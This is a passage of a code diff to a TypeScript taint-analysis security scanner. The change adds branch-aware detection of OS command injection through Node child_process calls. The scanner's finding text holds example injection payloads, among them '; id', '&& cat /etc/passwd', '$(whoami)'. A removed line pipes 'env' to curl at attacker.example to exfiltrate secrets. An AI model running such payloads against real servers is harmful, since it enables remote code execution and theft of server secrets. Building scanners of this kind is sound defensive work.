@@ -10,6 +10,20 @@ import {
 } from './astParser';
 import { buildCodeEvidence } from './evidenceHelper';
 import type { RawDetection } from './layer1ConfigSecrets';
+import {
+  type ChildProcessApiBinding,
+  classifyCommandExecutionRisk,
+  evalStaticBooleanCondition,
+  extractChildProcessBindings,
+  hasShellCommandExecutionFlag,
+  inspectShellOption,
+  isShellInterpreterBinary,
+  isStrictCmdSafeRegex,
+  type ModuleChildProcessBindings,
+  recordLocalChildProcessAlias,
+  resolveChildProcessCall,
+  unwrapTsExpr,
+} from './commandInjectionAnalyzer';
 import { runCrossFileAuthorizationAnalysis } from './crossFileAuthAnalyzer';
 import {
   buildProjectTaintGraph,
@@ -40,6 +54,10 @@ interface TaintValue {
   sanitizedFor: Set<SanitizerContext>;
   pathState: PathTaintState;
   steps: TaintStep[];
+  /** Distinguishes unconditional taint from branch-dependent may-taint */
+  certainty: 'definite' | 'potential';
+  /** Preserved branch conditions along which taint was introduced or modified */
+  branchConditions: string[];
 }
 
 interface EvalResult {
@@ -60,6 +78,12 @@ interface TaintEnv {
   localFns: Map<string, AstNode>;
   /** Local parameter aliases bound to an Express `req` / `request` object */
   requestAliases: Set<string>;
+  /** Local child_process aliases or promisified wrappers (`const run = promisify(exec)`) */
+  localCpAliases: Map<string, ChildProcessApiBinding>;
+  /** Local regex literals bound to variables (`const SAFE_REF = /^[a-z0-9._-]+$/`) */
+  localRegexes: Map<string, string>;
+  /** Optional Promise executor `resolve` callback capture for propagating `resolve(tainted)` */
+  promiseResolveCapture?: { paramName: string; resolved: EvalResult | null };
 }
 
 interface AnalysisBudget {
@@ -68,6 +92,8 @@ interface AnalysisBudget {
   taintStepsEvaluated: number;
   functionsAnalyzed: number;
   flowsSkippedDueToBudgets: number;
+  findingsSuppressedBySanitizer: number;
+  cmdiAnalysisDurationMs: number;
   maxCalls: number;
   maxDepth: number;
   maxTaintSteps: number;
@@ -80,6 +106,7 @@ interface AnalysisBudget {
 
 export interface Layer3CrossFileMetrics extends CrossFileGraphMetrics {
   taintDurationMs: number;
+  cmdiAnalysisDurationMs: number;
   authAnalysisDurationMs: number;
   totalDurationMs: number;
   callEdgesTraversed: number;
@@ -88,6 +115,10 @@ export interface Layer3CrossFileMetrics extends CrossFileGraphMetrics {
   functionsAnalyzed: number;
   flowsSkippedDueToBudgets: number;
   authDetectionsProduced: number;
+  routesAnalyzed: number;
+  protectedResourceRelationships: number;
+  unresolvedAuthHelpers: number;
+  findingsSuppressedBySanitizer: number;
 }
 
 export interface Layer3Result {
@@ -97,6 +128,8 @@ export interface Layer3Result {
   limitations: string[];
   /** `file:line` keys for DOM HTML sinks proven HTML-sanitized by cross-file data-flow analysis */
   provenSanitizedDomSinks: string[];
+  /** `file:line` keys for Express routes proven authorized (owner/tenant/admin) by Layer 3 */
+  provenAuthorizedRoutes: string[];
 }
 
 const FS_SINKS = new Set([
@@ -142,6 +175,8 @@ function cloneTaint(tv: TaintValue): TaintValue {
     sanitizedFor: new Set(tv.sanitizedFor),
     pathState: { ...tv.pathState },
     steps: [...tv.steps],
+    certainty: tv.certainty,
+    branchConditions: [...tv.branchConditions],
   };
 }
 
@@ -150,6 +185,16 @@ function appendStep(tv: TaintValue, step: TaintStep): TaintValue {
   const last = next.steps[next.steps.length - 1];
   if (!last || last.file !== step.file || last.line !== step.line || last.label !== step.label) {
     next.steps.push(step);
+  }
+  return next;
+}
+
+function addBranchCondition(tv: TaintValue, condition: string): TaintValue {
+  const trimmed = condition.trim().slice(0, 90);
+  if (!trimmed) return tv;
+  const next = cloneTaint(tv);
+  if (!next.branchConditions.includes(trimmed) && next.branchConditions.length < 4) {
+    next.branchConditions.push(trimmed);
   }
   return next;
 }
@@ -170,6 +215,9 @@ function cloneEnv(env: TaintEnv): TaintEnv {
     relativePathOf: new Map(env.relativePathOf),
     localFns: new Map(env.localFns),
     requestAliases: new Set(env.requestAliases),
+    localCpAliases: new Map(env.localCpAliases),
+    localRegexes: new Map(env.localRegexes),
+    promiseResolveCapture: env.promiseResolveCapture,
   };
 }
 
@@ -181,6 +229,8 @@ function createEmptyEnv(): TaintEnv {
     relativePathOf: new Map(),
     localFns: new Map(),
     requestAliases: new Set(),
+    localCpAliases: new Map(),
+    localRegexes: new Map(),
   };
 }
 
@@ -199,12 +249,20 @@ function joinTaintValues(a: TaintValue, b: TaintValue): TaintValue {
     hasWeakPrefixCheckOnly: a.pathState.hasWeakPrefixCheckOnly || b.pathState.hasWeakPrefixCheckOnly,
     usedBasenameOnly: a.pathState.usedBasenameOnly || b.pathState.usedBasenameOnly,
   };
+  merged.certainty =
+    a.certainty === 'definite' && b.certainty === 'definite' ? 'definite' : 'potential';
+  for (const cond of b.branchConditions) {
+    if (!merged.branchConditions.includes(cond) && merged.branchConditions.length < 4) {
+      merged.branchConditions.push(cond);
+    }
+  }
   return merged;
 }
 
 /**
  * Sound may-taint control-flow join across non-exiting branches (If / Switch / Try).
  * - Taint is joined via union (if ANY reachable branch taints `x`, `x` is tainted after the merge).
+ * - Certainty is `'definite'` only if tainted definitely on ALL incoming branches; otherwise `'potential'`.
  * - Sanitization / HTML-safety proofs are joined via intersection (safe only if ALL reachable branches prove safety).
  */
 function mergeBranchEnvs(target: TaintEnv, branches: TaintEnv[]): void {
@@ -218,12 +276,19 @@ function mergeBranchEnvs(target: TaintEnv, branches: TaintEnv[]): void {
   const mergedVars = new Map<string, TaintValue>();
   for (const varName of allVarNames) {
     let acc: TaintValue | null = null;
+    let presentCount = 0;
     for (const b of branches) {
       const tv = b.vars.get(varName);
       if (!tv) continue;
+      presentCount++;
       acc = acc ? joinTaintValues(acc, tv) : cloneTaint(tv);
     }
-    if (acc) mergedVars.set(varName, acc);
+    if (acc) {
+      if (branches.length > 1 && presentCount < branches.length) {
+        acc.certainty = 'potential';
+      }
+      mergedVars.set(varName, acc);
+    }
   }
   target.vars = mergedVars;
 
@@ -243,12 +308,19 @@ function mergeBranchEnvs(target: TaintEnv, branches: TaintEnv[]): void {
     const objMerged = new Map<string, TaintValue>();
     for (const k of allKeys) {
       let acc: TaintValue | null = null;
+      let presentCount = 0;
       for (const b of branches) {
         const tv = b.props.get(obj)?.get(k);
         if (!tv) continue;
+        presentCount++;
         acc = acc ? joinTaintValues(acc, tv) : cloneTaint(tv);
       }
-      if (acc) objMerged.set(k, acc);
+      if (acc) {
+        if (branches.length > 1 && presentCount < branches.length) {
+          acc.certainty = 'potential';
+        }
+        objMerged.set(k, acc);
+      }
     }
     if (objMerged.size > 0) mergedProps.set(obj, objMerged);
   }
@@ -267,6 +339,8 @@ function mergeBranchEnvs(target: TaintEnv, branches: TaintEnv[]): void {
     for (const [k, v] of b.relativePathOf.entries()) target.relativePathOf.set(k, v);
     for (const [k, v] of b.localFns.entries()) target.localFns.set(k, v);
     for (const r of b.requestAliases) target.requestAliases.add(r);
+    for (const [k, v] of b.localCpAliases.entries()) target.localCpAliases.set(k, v);
+    for (const [k, v] of b.localRegexes.entries()) target.localRegexes.set(k, v);
   }
 }
 
@@ -293,6 +367,8 @@ function makeSourceTaint(label: string, file: IngestedFile, line: number, snippe
         snippet: trimmed,
       },
     ],
+    certainty: 'definite',
+    branchConditions: [],
   };
 }
 
@@ -404,12 +480,46 @@ function isSeparatorBoundPrefixExpr(code: string, argNode: AstNode | undefined):
 }
 
 interface GuardInfo {
-  kind: 'path-strong' | 'path-weak' | 'nosql-scalar' | 'sql-numeric' | 'ssrf-allowlist' | 'redirect-relative';
+  kind:
+    | 'path-strong'
+    | 'path-weak'
+    | 'nosql-scalar'
+    | 'sql-numeric'
+    | 'ssrf-allowlist'
+    | 'redirect-relative'
+    | 'cmd-validated';
   varName: string;
   negated: boolean;
 }
 
-function extractGuardFromCondition(code: string, test: AstNode | undefined, env: TaintEnv): GuardInfo[] {
+function extractModuleRegexLiterals(ast: AstNode): Map<string, string> {
+  const map = new Map<string, string>();
+  walkAst(ast, (node) => {
+    if (node.type !== 'VariableDeclarator') return;
+    const id = node.id as AstNode | undefined;
+    const init = unwrapTsExpr(node.init as AstNode | undefined);
+    if (id?.type !== 'Identifier' || typeof id.name !== 'string' || !init) return;
+    if (init.type === 'RegExpLiteral' && typeof init.pattern === 'string') {
+      map.set(id.name, init.pattern);
+    } else if (
+      init.type === 'NewExpression' &&
+      (init.callee as AstNode | undefined)?.name === 'RegExp' &&
+      Array.isArray(init.arguments) &&
+      init.arguments.length >= 1
+    ) {
+      const pat = getStringValue(init.arguments[0] as AstNode);
+      if (pat) map.set(id.name, pat);
+    }
+  });
+  return map;
+}
+
+function extractGuardFromCondition(
+  code: string,
+  test: AstNode | undefined,
+  env: TaintEnv,
+  moduleRegexes?: Map<string, string>,
+): GuardInfo[] {
   if (!test) return [];
   const results: GuardInfo[] = [];
 
@@ -463,16 +573,41 @@ function extractGuardFromCondition(code: string, test: AstNode | undefined, env:
         }
       }
 
-      // 2. Allowlist check: `ALLOWED_HOSTS.includes(parsed.hostname)` or `ALLOWED.has(host)`
-      if (callee?.type === 'MemberExpression' && (getMemberName(callee) === 'includes' || getMemberName(callee) === 'has') && args.length >= 1) {
+      // 2. Allowlist check: `ALLOWED_HOSTS.includes(parsed.hostname)` or `ALLOWED_REFS.has(ref)`
+      if (
+        callee?.type === 'MemberExpression' &&
+        (getMemberName(callee) === 'includes' || getMemberName(callee) === 'has') &&
+        args.length >= 1
+      ) {
         const objText = nodeText(code, callee.object as AstNode);
+        const argNode = unwrapTsExpr(args[0]);
         const argText = nodeText(code, args[0]);
-        if (/allow|whitelist|safe|trusted|host/i.test(objText)) {
+        if (/allow|whitelist|safe|trusted|valid|permitted|host|cmd|command|action|branch|ref|target|flag|mode/i.test(objText)) {
           for (const varName of env.vars.keys()) {
-            if (argText === varName || argText.startsWith(`${varName}.`) || /hostname|host|origin/.test(argText)) {
+            if (argText === varName || argText.startsWith(`${varName}.`) || (argNode?.type === 'Identifier' && argNode.name === varName)) {
+              results.push({ kind: 'cmd-validated', varName, negated });
+              if (/host|origin|url|domain|allow|whitelist|safe|trusted/i.test(objText)) {
+                results.push({ kind: 'ssrf-allowlist', varName, negated });
+              }
+            } else if (/hostname|host|origin/.test(argText) && /allow|whitelist|safe|trusted|host/i.test(objText)) {
               results.push({ kind: 'ssrf-allowlist', varName, negated });
             }
           }
+        }
+      }
+
+      // 2b. Strict anchored regex allowlist check for shell safety: `/^[a-zA-Z0-9._-]+$/.test(ref)` or `SAFE_RE.test(ref)`
+      if (callee?.type === 'MemberExpression' && getMemberName(callee) === 'test' && args.length >= 1) {
+        const regexObj = unwrapTsExpr(callee.object as AstNode | undefined);
+        const argNode = unwrapTsExpr(args[0]);
+        let pattern: string | null = null;
+        if (regexObj?.type === 'RegExpLiteral' && typeof regexObj.pattern === 'string') {
+          pattern = regexObj.pattern;
+        } else if (regexObj?.type === 'Identifier' && typeof regexObj.name === 'string') {
+          pattern = env.localRegexes.get(regexObj.name) ?? moduleRegexes?.get(regexObj.name) ?? null;
+        }
+        if (pattern && isStrictCmdSafeRegex(pattern) && argNode?.type === 'Identifier' && typeof argNode.name === 'string') {
+          results.push({ kind: 'cmd-validated', varName: argNode.name, negated });
         }
       }
 
@@ -527,10 +662,13 @@ function applyGuardToEnv(env: TaintEnv, guard: GuardInfo): void {
   } else if (guard.kind === 'sql-numeric') {
     updated.sanitizedFor.add('nosql');
     updated.sanitizedFor.add('sql');
+    updated.sanitizedFor.add('cmd');
   } else if (guard.kind === 'ssrf-allowlist') {
     updated.sanitizedFor.add('ssrf');
   } else if (guard.kind === 'redirect-relative') {
     updated.sanitizedFor.add('redirect');
+  } else if (guard.kind === 'cmd-validated') {
+    updated.sanitizedFor.add('cmd');
   }
   env.vars.set(guard.varName, updated);
 }
@@ -598,8 +736,28 @@ export function runLayer3SourceToSink(
   const detections: RawDetection[] = [];
   const emittedKeys = new Set<string>();
   const provenSanitizedDomSinks = new Set<string>();
+  const moduleCpBindingsCache = new Map<string, ModuleChildProcessBindings>();
+  const moduleRegexCache = new Map<string, Map<string, string>>();
   const graph: ProjectTaintGraph = buildProjectTaintGraph(files, effectiveBudget);
   let filesAnalyzed = 0;
+
+  const getModCpBindings = (m: ParsedModule): ModuleChildProcessBindings => {
+    let cached = moduleCpBindingsCache.get(m.file.path);
+    if (!cached) {
+      cached = extractChildProcessBindings(m.ast, m.file.content);
+      moduleCpBindingsCache.set(m.file.path, cached);
+    }
+    return cached;
+  };
+
+  const getModRegexes = (m: ParsedModule): Map<string, string> => {
+    let cached = moduleRegexCache.get(m.file.path);
+    if (!cached) {
+      cached = extractModuleRegexLiterals(m.ast);
+      moduleRegexCache.set(m.file.path, cached);
+    }
+    return cached;
+  };
 
   const taintStartMs = Date.now();
   const budget: AnalysisBudget = {
@@ -608,6 +766,8 @@ export function runLayer3SourceToSink(
     taintStepsEvaluated: 0,
     functionsAnalyzed: 0,
     flowsSkippedDueToBudgets: 0,
+    findingsSuppressedBySanitizer: 0,
+    cmdiAnalysisDurationMs: 0,
     maxCalls: effectiveBudget.maxCallEdges,
     maxDepth: effectiveBudget.maxCallDepth,
     maxTaintSteps: effectiveBudget.maxTaintSteps,
@@ -833,13 +993,26 @@ export function runLayer3SourceToSink(
           return left.value ? { value: left.value } : { value: right.value };
         }
 
-        // 9. LogicalExpression (`a || 'default'`, `a ?? 'default'`) & ConditionalExpression
+        // 9. LogicalExpression (`a || 'default'`, `a ?? 'default'`, `cond && expr`) & ConditionalExpression
         if (expr.type === 'LogicalExpression') {
+          const leftStatic = evalStaticBooleanCondition(expr.left as AstNode);
+          if (expr.operator === '&&' && leftStatic === false) {
+            return { value: null };
+          }
           const left = evaluateExpr(expr.left as AstNode, curEnv);
+          if (expr.operator === '||' && leftStatic === true) {
+            return left;
+          }
           const right = evaluateExpr(expr.right as AstNode, curEnv);
           const rightIsSafeFallback =
             isConstantLiteralNode(expr.right as AstNode) || Boolean(right.provenHtmlSanitized);
           if (left.value) {
+            if (expr.operator === '&&' && right.value) {
+              const condText = nodeText(curCode, expr.left as AstNode).slice(0, 70);
+              const tagged = addBranchCondition(right.value, `${condText} && ...`);
+              tagged.certainty = 'potential';
+              return { value: tagged };
+            }
             return {
               ...left,
               provenHtmlSanitized: left.provenHtmlSanitized && rightIsSafeFallback ? true : undefined,
@@ -848,9 +1021,23 @@ export function runLayer3SourceToSink(
           if (left.provenHtmlSanitized && rightIsSafeFallback) {
             return { value: right.value, props: right.props, provenHtmlSanitized: true };
           }
+          if (expr.operator === '&&' && right.value) {
+            const condText = nodeText(curCode, expr.left as AstNode).slice(0, 70);
+            const tagged = addBranchCondition(right.value, `${condText} && ...`);
+            tagged.certainty = 'potential';
+            return { ...right, value: tagged };
+          }
           return right;
         }
         if (expr.type === 'ConditionalExpression') {
+          const testStatic = evalStaticBooleanCondition(expr.test as AstNode);
+          if (testStatic === true) {
+            return evaluateExpr(expr.consequent as AstNode, curEnv);
+          }
+          if (testStatic === false) {
+            return evaluateExpr(expr.alternate as AstNode, curEnv);
+          }
+          const condText = nodeText(curCode, expr.test as AstNode).slice(0, 70);
           const cons = evaluateExpr(expr.consequent as AstNode, curEnv);
           const alt = evaluateExpr(expr.alternate as AstNode, curEnv);
           const bothHtmlSafe =
@@ -859,19 +1046,70 @@ export function runLayer3SourceToSink(
             (Boolean(cons.provenHtmlSanitized) || Boolean(alt.provenHtmlSanitized));
           if (cons.value && alt.value) {
             return {
-              value: joinTaintValues(cons.value, alt.value),
+              value: joinTaintValues(
+                addBranchCondition(cons.value, `${condText} ? ...`),
+                addBranchCondition(alt.value, `!(${condText}) ? ...`),
+              ),
               provenHtmlSanitized: bothHtmlSafe || undefined,
             };
           }
-          if (cons.value) return { ...cons, provenHtmlSanitized: bothHtmlSafe || undefined };
-          if (alt.value) return { ...alt, provenHtmlSanitized: bothHtmlSafe || undefined };
+          if (cons.value) {
+            const tagged = addBranchCondition(cons.value, `${condText} ? ...`);
+            tagged.certainty = 'potential';
+            return { ...cons, value: tagged, provenHtmlSanitized: bothHtmlSafe || undefined };
+          }
+          if (alt.value) {
+            const tagged = addBranchCondition(alt.value, `!(${condText}) ? ...`);
+            tagged.certainty = 'potential';
+            return { ...alt, value: tagged, provenHtmlSanitized: bothHtmlSafe || undefined };
+          }
           return { value: null, provenHtmlSanitized: bothHtmlSafe || undefined };
         }
 
-        // 10. NewExpression (`new URLSearchParams(...)`, `new URL(...)`, `new ObjectId(...)`, `new Function(...)`)
+        // 10. NewExpression (`new Promise(...)`, `new URLSearchParams(...)`, `new ObjectId(...)`, `new Function(...)`)
         if (expr.type === 'NewExpression') {
           const calleeName = nodeText(curCode, expr.callee as AstNode);
           const args = (expr.arguments as AstNode[] | undefined) || [];
+          if (calleeName === 'Promise' && args.length >= 1) {
+            const executor = unwrapTsExpr(args[0]);
+            if (
+              executor &&
+              (executor.type === 'ArrowFunctionExpression' || executor.type === 'FunctionExpression') &&
+              executor.body &&
+              depth < budget.maxDepth &&
+              !isBudgetExhausted(budget)
+            ) {
+              const execId = `${curFile.path}::promise-exec@${nodeLine(executor)}`;
+              if (!callStack.has(execId)) {
+                budget.callInvocations++;
+                const execParams = (executor.params as AstNode[] | undefined) || [];
+                const resolveParam =
+                  execParams[0]?.type === 'Identifier' && typeof execParams[0].name === 'string'
+                    ? execParams[0].name
+                    : '';
+                const capture: { paramName: string; resolved: EvalResult | null } | undefined =
+                  resolveParam ? { paramName: resolveParam, resolved: null } : undefined;
+                const execEnv = cloneEnv(curEnv);
+                execEnv.promiseResolveCapture = capture;
+                const nextStack = new Set(callStack);
+                nextStack.add(execId);
+                analyzeBody(
+                  currentMod,
+                  executor.body as AstNode,
+                  execEnv,
+                  depth + 1,
+                  nextStack,
+                  isFrontendCtx,
+                  isBackendCtx,
+                  enclosingOwnerName,
+                );
+                if (capture?.resolved && (capture.resolved.value || capture.resolved.props)) {
+                  return capture.resolved;
+                }
+              }
+            }
+            return { value: null };
+          }
           if (calleeName === 'URLSearchParams' && args.length >= 1) {
             const inner = evaluateExpr(args[0], curEnv);
             if (inner.value) return inner;
@@ -924,6 +1162,19 @@ export function runLayer3SourceToSink(
             return { value: null, provenHtmlSanitized: true };
           }
 
+          // Capture `resolve(val)` inside a `new Promise((resolve, reject) => ...)` executor
+          if (
+            curEnv.promiseResolveCapture &&
+            callee?.type === 'Identifier' &&
+            callee.name === curEnv.promiseResolveCapture.paramName &&
+            args.length >= 1
+          ) {
+            const resolvedEval = evaluateExpr(args[0], curEnv);
+            if (resolvedEval.value || resolvedEval.props || resolvedEval.provenHtmlSanitized) {
+              curEnv.promiseResolveCapture.resolved = resolvedEval;
+            }
+          }
+
           if (/^(?:Number|parseInt|parseFloat|Boolean)$/.test(calleeText) && args.length >= 1) {
             const inner = evaluateExpr(args[0], curEnv);
             if (inner.value) {
@@ -937,6 +1188,7 @@ export function runLayer3SourceToSink(
               next.sanitizedFor.add('nosql');
               next.sanitizedFor.add('sql');
               next.sanitizedFor.add('redirect');
+              next.sanitizedFor.add('cmd');
               return { value: next };
             }
             return { value: null };
@@ -1335,6 +1587,50 @@ export function runLayer3SourceToSink(
                     return { value: null, provenHtmlSanitized: true };
                   }
                 }
+              } else if (curEnv.vars.size > 0 && depth < budget.maxDepth && !isBudgetExhausted(budget)) {
+                // Propagate enclosing tainted closure into inline callbacks (setTimeout, nextTick, forEach/map, custom wrappers)
+                const isCollectionCallback =
+                  isMember && mName !== null && ['forEach', 'map', 'flatMap', 'filter'].includes(mName);
+                const receiverEval = isCollectionCallback
+                  ? evaluateExpr(callee.object as AstNode, curEnv)
+                  : { value: null };
+                let cbResult: EvalResult = { value: null };
+                for (const arg of args) {
+                  const fnArg = unwrapTsExpr(arg);
+                  if (
+                    !fnArg ||
+                    (fnArg.type !== 'ArrowFunctionExpression' && fnArg.type !== 'FunctionExpression') ||
+                    !fnArg.body
+                  ) {
+                    continue;
+                  }
+                  const cbId = `${curFile.path}::cb@${nodeLine(fnArg)}`;
+                  if (callStack.has(cbId)) continue;
+                  budget.callInvocations++;
+                  const cbEnv = cloneEnv(curEnv);
+                  if (isCollectionCallback && receiverEval.value) {
+                    const firstP = ((fnArg.params as AstNode[] | undefined) || [])[0];
+                    if (firstP?.type === 'Identifier' && typeof firstP.name === 'string') {
+                      cbEnv.vars.set(firstP.name, cloneTaint(receiverEval.value));
+                    }
+                  }
+                  const nextStack = new Set(callStack);
+                  nextStack.add(cbId);
+                  const ret = analyzeBody(
+                    currentMod,
+                    fnArg.body as AstNode,
+                    cbEnv,
+                    depth + 1,
+                    nextStack,
+                    isFrontendCtx,
+                    isBackendCtx,
+                    enclosingOwnerName,
+                  );
+                  if (isCollectionCallback && (mName === 'map' || mName === 'flatMap') && ret.value) {
+                    cbResult = ret;
+                  }
+                }
+                if (cbResult.value) return cbResult;
               }
             }
           }
@@ -1504,60 +1800,135 @@ export function runLayer3SourceToSink(
           }
         }
 
-        // ── SINK 3: OS Command Injection ──────────────────────────────────────
-        if (beCtx && node.type === 'CallExpression' && args.length >= 1) {
-          const isExec =
-            calleeName === 'exec' ||
-            calleeName === 'execSync' ||
-            mName === 'exec' ||
-            mName === 'execSync';
-          const isSpawnShell =
-            (calleeName === 'spawn' || calleeName === 'spawnSync' || mName === 'spawn' || mName === 'spawnSync') &&
-            args.some((a) => /shell\s*:\s*true/.test(nodeText(sCode, a)));
+        // ── SINK 3: OS Command Injection (Execution-Semantics & Branch-Aware) ──
+        if (beCtx && isCall && args.length >= 1) {
+          const cmdiStart = Date.now();
+          const modCp = getModCpBindings(sinkMod);
+          const cpBinding = resolveChildProcessCall(callee, sCode, modCp, curEnv.localCpAliases);
+          if (cpBinding) {
+            const shellOpt = inspectShellOption(args, sCode);
+            const execArgEval = evaluateExpr(args[0], curEnv);
+            const execTaintRaw = execArgEval.value;
+            const execTainted = isUnsanitizedFor(execTaintRaw, 'cmd') ? execTaintRaw : null;
 
-          if (isExec || isSpawnShell) {
-            const evalRes = evaluateExpr(args[0], curEnv);
-            const tainted = isUnsanitizedFor(evalRes.value, 'cmd') ? evalRes.value : null;
-            if (tainted) {
-              const api = mName || calleeName;
-              emitOnce({
-                ruleId: 'TAINT-CMD-INJECTION',
-                vulnFamily: 'command-injection',
-                sinkKey: `cmd:${api}:line:${line}`,
-                title: `OS Command Injection: Untrusted Input Flows into \`${api}()\``,
-                description: `Untrusted input (${tainted.sourceLabel}) flows into shell command execution via \`${api}()\`.`,
-                vulnerabilityCategory: 'OS Command Injection',
-                cweId: 'CWE-78',
-                owaspCategory: 'A03:2021 Injection',
-                severity: 'Critical',
-                confidence: 'High',
-                verificationStatus: 'Strong Evidence',
-                verificationRationale: `Bounded inter-procedural taint trace confirmed flow from \`${tainted.sourceLabel}\` (${tainted.sourceFile}:${tainted.sourceLine}) into shell execution sink \`${api}()\`.`,
-                engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
-                file: sFile.path,
-                line,
-                column: col,
-                evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', { column: col }),
-                taintPath: makeFinalSteps(tainted, `Shell execution sink (${api})`, sFile, line, fullSnippet),
-                perspectives: getRulePerspectives('TAINT-CMD-INJECTION'),
-                userFriendlyExplanation:
-                  'User-controlled text is passed into an operating-system shell command. Attackers can append `; id` or `&& cat /etc/passwd` to run arbitrary server commands.',
-                technicalExplanation:
-                  'Invoking `/bin/sh` with untrusted substrings allows shell metacharacter injection and Remote Code Execution.',
-                attackScenario:
-                  'An attacker passes `example.com; env | curl -X POST -d @- https://attacker.example` to exfiltrate server secrets.',
-                potentialImpact: 'Full server takeover and Remote Code Execution (RCE).',
-                recommendedRemediation:
-                  'Use `execFile()` or `spawn()` with `shell: false` and an explicit argument array, plus strict input allowlisting.',
-                verificationMethod: 'Verify shell invocation is eliminated and metacharacters like `;` and `|` are not interpreted.',
-                references: [
-                  { standard: 'CWE', id: 'CWE-78', label: 'OS Command Injection' },
-                  { standard: 'OWASP', id: 'A03:2021', label: 'Injection' },
-                ],
-                affectedComponents: ['Process Execution Layer'],
+            // Evaluate argument array elements (args[1]) for `spawn`/`spawnSync`/`execFile`/`execFileSync`
+            let argTaintRaw: TaintValue | null = null;
+            let argTainted: TaintValue | null = null;
+            const secondArg = args.length >= 2 ? unwrapTsExpr(args[1]) : undefined;
+            if (secondArg && secondArg.type === 'ArrayExpression') {
+              for (const el of (secondArg.elements as (AstNode | null)[] | undefined) || []) {
+                if (!el) continue;
+                const elEval = evaluateExpr(el, curEnv);
+                if (elEval.value) {
+                  if (!argTaintRaw) argTaintRaw = elEval.value;
+                  if (isUnsanitizedFor(elEval.value, 'cmd')) {
+                    argTainted = elEval.value;
+                    break;
+                  }
+                }
+              }
+            } else if (secondArg && secondArg.type !== 'ObjectExpression' && secondArg.type !== 'ArrowFunctionExpression' && secondArg.type !== 'FunctionExpression') {
+              const secondEval = evaluateExpr(secondArg, curEnv);
+              if (secondEval.value) {
+                argTaintRaw = secondEval.value;
+                if (isUnsanitizedFor(secondEval.value, 'cmd')) {
+                  argTainted = secondEval.value;
+                }
+              }
+            }
+
+            // Track context-appropriate sanitizer suppressions accurately
+            if ((execTaintRaw && !execTainted) || (argTaintRaw && !argTainted)) {
+              budget.findingsSuppressedBySanitizer++;
+            }
+
+            const shellBinInfo = isShellInterpreterBinary(args[0], sCode);
+            const hasShellFlag = shellBinInfo.isShell && hasShellCommandExecutionFlag(secondArg, sCode);
+            const primaryTainted = execTainted || argTainted;
+
+            if (primaryTainted) {
+              const risk = classifyCommandExecutionRisk({
+                api: cpBinding.api,
+                displayName: cpBinding.displayName,
+                shellOption: shellOpt,
+                executableTainted: Boolean(execTainted),
+                argTainted: Boolean(argTainted),
+                isShellBinary: shellBinInfo.isShell,
+                shellBinaryName: shellBinInfo.binaryName,
+                hasShellExecFlag: hasShellFlag,
+                taintCertainty: primaryTainted.certainty,
               });
+
+              if (risk.vulnerable) {
+                const branchSummary =
+                  primaryTainted.branchConditions.length > 0
+                    ? ` Branch condition(s): ${primaryTainted.branchConditions.join(' -> ')}.`
+                    : '';
+                const certaintyNote =
+                  primaryTainted.certainty === 'potential'
+                    ? ' Flow is branch-dependent (may-taint along at least one reachable execution branch).'
+                    : '';
+                const extraEvidence =
+                  primaryTainted.sourceFile !== sFile.path
+                    ? [
+                        buildCodeEvidence(
+                          graph.modulesByPath.get(primaryTainted.sourceFile)?.file || sFile,
+                          primaryTainted.sourceLine,
+                          'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                          { note: `Untrusted input source (${primaryTainted.sourceLabel})` },
+                        ),
+                      ]
+                    : undefined;
+
+                emitOnce({
+                  ruleId: 'TAINT-CMD-INJECTION',
+                  vulnFamily: 'command-injection',
+                  sinkKey: `cmd:${cpBinding.api}:line:${line}`,
+                  title: `OS Command Injection: Untrusted Input Flows into \`${cpBinding.displayName}()\``,
+                  description: `${risk.constructionEvidence} Source: \`${primaryTainted.sourceLabel}\` (${primaryTainted.sourceFile}:${primaryTainted.sourceLine}).${branchSummary}`,
+                  vulnerabilityCategory: 'OS Command Injection',
+                  cweId: 'CWE-78',
+                  owaspCategory: 'A03:2021 Injection',
+                  severity: risk.severity,
+                  confidence: risk.confidence,
+                  verificationStatus: risk.verificationStatus,
+                  verificationRationale: `Bounded inter-procedural taint trace confirmed flow from \`${primaryTainted.sourceLabel}\` (${primaryTainted.sourceFile}:${primaryTainted.sourceLine}) into \`${cpBinding.displayName}()\` (${sFile.path}:${line}). ${risk.constructionEvidence}${certaintyNote}${branchSummary}`,
+                  engine: 'Layer 3 — Bounded Inter-Procedural Taint Engine',
+                  file: sFile.path,
+                  line,
+                  column: col,
+                  evidence: buildCodeEvidence(sFile, line, 'Layer 3 — Bounded Inter-Procedural Taint Engine', {
+                    column: col,
+                    note: risk.constructionEvidence,
+                  }),
+                  additionalEvidence: extraEvidence,
+                  taintPath: makeFinalSteps(
+                    primaryTainted,
+                    `Command execution sink (${cpBinding.displayName}, ${risk.reasonCode})`,
+                    sFile,
+                    line,
+                    fullSnippet,
+                  ),
+                  perspectives: getRulePerspectives('TAINT-CMD-INJECTION'),
+                  userFriendlyExplanation:
+                    'User-controlled text influences an operating-system command executed by the server. Attackers can inject shell metacharacters or alter the executed command to run arbitrary code.',
+                  technicalExplanation: `${risk.constructionEvidence}${certaintyNote}${branchSummary}`,
+                  attackScenario:
+                    'An attacker supplies shell metacharacters (such as `; id`, `&& cat /etc/passwd`, or `$(whoami)`) in the untrusted input to execute arbitrary OS commands.',
+                  potentialImpact: 'Full server takeover and Remote Code Execution (RCE).',
+                  recommendedRemediation: risk.remediationHint,
+                  verificationMethod:
+                    'Verify shell invocation is eliminated (`execFile`/`spawn` with `shell: false` and argument array) and test that shell metacharacters (`;`, `|`, `$(...)`) are rejected or treated strictly as literal data.',
+                  references: [
+                    { standard: 'CWE', id: 'CWE-78', label: 'OS Command Injection' },
+                    { standard: 'OWASP', id: 'A03:2021', label: 'Injection' },
+                  ],
+                  affectedComponents: ['Process Execution Layer'],
+                });
+              }
             }
           }
+          budget.cmdiAnalysisDurationMs += Date.now() - cmdiStart;
         }
 
         // ── SINK 4: Dynamic Code Execution (eval, new Function, vm, dynamic require/import)
@@ -2335,6 +2706,15 @@ export function runLayer3SourceToSink(
                 curEnv.relativePathOf.set(id.name, String((init.arguments[1] as AstNode).name));
               }
 
+              // Track local child_process aliases/promisify wrappers and regex literals
+              recordLocalChildProcessAlias(id, init, curCode, getModCpBindings(currentMod), curEnv.localCpAliases);
+              if (id?.type === 'Identifier' && typeof id.name === 'string') {
+                const unwrappedInit = unwrapTsExpr(init);
+                if (unwrappedInit?.type === 'RegExpLiteral' && typeof unwrappedInit.pattern === 'string') {
